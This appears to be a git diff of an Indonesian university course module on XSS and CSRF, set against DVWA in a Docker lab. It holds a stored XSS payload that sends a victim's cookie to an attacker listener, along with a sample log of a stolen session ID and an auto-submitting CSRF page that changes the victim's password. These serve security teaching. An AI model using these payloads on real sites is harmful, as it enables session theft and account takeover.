@@ -1,6 +1,7 @@
 # 🎭 Pertemuan 10: Web Application Security - XSS & CSRF
 
 ## Daftar Isi
+0. [Setup Lab](#0-setup-lab)
 1. [Apa itu Cross-Site Scripting (XSS)?](#1-apa-itu-cross-site-scripting-xss)
 2. [Jenis-Jenis XSS](#2-jenis-jenis-xss)
 3. [Hands-On: Stored XSS untuk Pencurian Cookie](#3-hands-on-stored-xss-untuk-pencurian-cookie)
@@ -8,6 +9,22 @@
 5. [Hands-On: CSRF Attack dengan Auto-Submit Form](#5-hands-on-csrf-attack-dengan-auto-submit-form)
 6. [Deteksi dan Pencegahan](#6-deteksi-dan-pencegahan)
 7. [Latihan Mandiri](#7-latihan-mandiri)
+
+---
+
+## 0. Setup Lab
+
+Pertemuan ini memakai **lab yang sama dengan Pertemuan 9**. Kalau container belum jalan:
+
+```bash
+cd Network-Security-Course-Bank/Labs
+docker compose -f docker-compose-p9.yml up -d
+docker compose -f docker-compose-p9.yml ps
+```
+
+Kalau ini pertama kali lab dijalankan, ikuti langkah **"Create / Reset Database"** di `Pertemuan9.md` section 0 sebelum lanjut — tanpa langkah itu login DVWA akan selalu gagal.
+
+Container attacker untuk pertemuan ini adalah `attacker-web` (sudah ada tools dari Pertemuan 9: `sqlmap`, `curl`, dll). Untuk lab ini kita hanya butuh browser + Python HTTP server, tidak perlu tool tambahan.
 
 ---
 
@@ -40,17 +57,24 @@ Masukkan script berikut di kolom komentar:
 ### 3.3 Pencurian Cookie
 Tujuannya adalah mengirim `document.cookie` milik korban ke server penyerang.
 
-1. **Di Kali (Attacker)**: Jalankan listener sederhana.
+1. **Di container `attacker-web`**: Jalankan listener sederhana.
 ```bash
+docker compose -f ../Labs/docker-compose-p9.yml exec attacker-web bash
 python3 -m http.server 8000
 ```
+Biarkan terminal ini tetap terbuka (listener berjalan di foreground).
 
-2. **Kirim Payload XSS**: Masukkan ini di DVWA:
+2. **Kirim Payload XSS**: Buka tab browser lain (simulasi "korban"), masuk ke DVWA → XSS (Stored) → masukkan payload ini di kolom komentar:
 ```html
-<script>document.location='http://172.20.0.5:8000/steal?cookie=' + document.cookie;</script>
+<script>document.location='http://localhost:8000/steal?cookie=' + document.cookie;</script>
 ```
+> Port 8000 sudah di-publish ke host lewat `docker-compose-p9.yml`, jadi `localhost:8000` dari browser host akan sampai ke listener di dalam container `attacker-web`.
 
-3. **Lihat Log**: Di terminal Kali, Anda akan melihat request masuk yang berisi session ID korban.
+3. **Lihat Log**: Di terminal `attacker-web`, akan muncul baris log request masuk berisi `PHPSESSID` korban, contoh:
+```
+172.20.0.1 - - [.../.../..] "GET /steal?cookie=PHPSESSID=abcdef123... HTTP/1.1" 404 -
+```
+Status `404` normal (karena endpoint `/steal` memang tidak ada) — yang penting cookie-nya sudah tercatat di log.
 
 ---
 
@@ -70,14 +94,14 @@ Di DVWA menu **CSRF**, perhatikan URL saat mengubah password:
 `http://localhost:8080/vulnerabilities/csrf/?password_new=hacked&password_conf=hacked&Change=Change`
 
 ### 5.3 Membuat Exploit Page
-Buat file HTML di mesin penyerang:
+Buat file `csrf_attack.html` di komputer Anda sendiri (host, bukan di dalam container):
 
 ```html
 <!-- csrf_attack.html -->
 <html>
   <body onload="document.forms[0].submit()">
     <h1>Selamat! Anda memenangkan Hadiah!</h1>
-    <form action="http://172.20.0.10/vulnerabilities/csrf/" method="GET">
+    <form action="http://localhost:8080/vulnerabilities/csrf/" method="GET">
       <input type="hidden" name="password_new" value="rahasia123" />
       <input type="hidden" name="password_conf" value="rahasia123" />
       <input type="hidden" name="Change" value="Change" />
@@ -87,7 +111,10 @@ Buat file HTML di mesin penyerang:
 ```
 
 ### 5.4 Eksekusi
-Jika admin membuka link `csrf_attack.html` saat sedang login di DVWA, password mereka akan otomatis berubah menjadi `rahasia123`.
+1. Pastikan Anda sedang login di DVWA (`http://localhost:8080`) di tab browser yang sama.
+2. Buka file `csrf_attack.html` tersebut langsung dari file explorer (double click), atau `file:///path/ke/csrf_attack.html`.
+3. Form akan otomatis submit ke `localhost:8080` membawa session cookie Anda yang sedang login.
+4. Cek: masuk ke DVWA → coba login ulang dengan password `rahasia123` → **berhasil**, membuktikan password sudah berubah tanpa Anda sadari.
 
 ---
 
@@ -112,3 +139,10 @@ Coba menu **XSS (Reflected)**. Buatlah sebuah URL yang jika diklik orang lain ak
 
 ### Latihan 2: CSP Bypass
 Baca artikel tentang bagaimana cara membypass Content Security Policy (CSP) yang lemah menggunakan teknik **JSONP callback**.
+
+---
+
+## 📚 Repository
+GitHub: https://github.com/Muhammad-Ikhwan-Fathulloh/Network-Security-Course-Bank
+
+Lab compose: `Labs/docker-compose-p9.yml` (sama dengan Pertemuan 9)
